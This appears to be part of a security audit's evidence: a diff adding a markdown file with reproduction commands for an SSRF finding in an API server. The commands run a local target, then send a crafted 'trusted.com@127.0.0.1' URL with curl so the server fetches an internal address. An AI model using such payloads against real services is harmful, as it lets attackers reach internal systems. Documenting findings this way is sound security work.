@@ -1,0 +1,28 @@
+# Commands run for finding 01 (SSRF to internal address)
+
+Run from the repository root, with the API server and a local target server running:
+
+```
+# 1. local "internal" target: any GET returns a private page and is logged
+python3 evidence/01-ssrf/target_server.py 9099 evidence/01-ssrf/target_access.log &
+
+# 2. the API server
+uv run uvicorn apps.server:create_app --factory --host 0.0.0.0 --port 8000 &
+# (server log: evidence/02-no-auth/server.log)
+
+# 3. show that URL normalization keeps the userinfo part
+uv run python -c "from ingestion.sources.base import canonicalize_url; \
+  print(canonicalize_url('http://trusted.com@127.0.0.1:9099/documentation'))"
+
+# 4. send the URL as the query
+curl -sS -X POST http://localhost:8000/query \
+  -H 'Content-Type: application/json' \
+  -d '{"query":"http://trusted.com@127.0.0.1:9099/documentation","top_k":3}'
+
+# 5. inspect what the server stored
+tail -2 data/provenance_manifest.jsonl
+tail -1 data/knowledge_corpus.jsonl
+cat evidence/01-ssrf/target_access.log
+```
+
+Raw output: `evidence/01-ssrf/output.txt`.
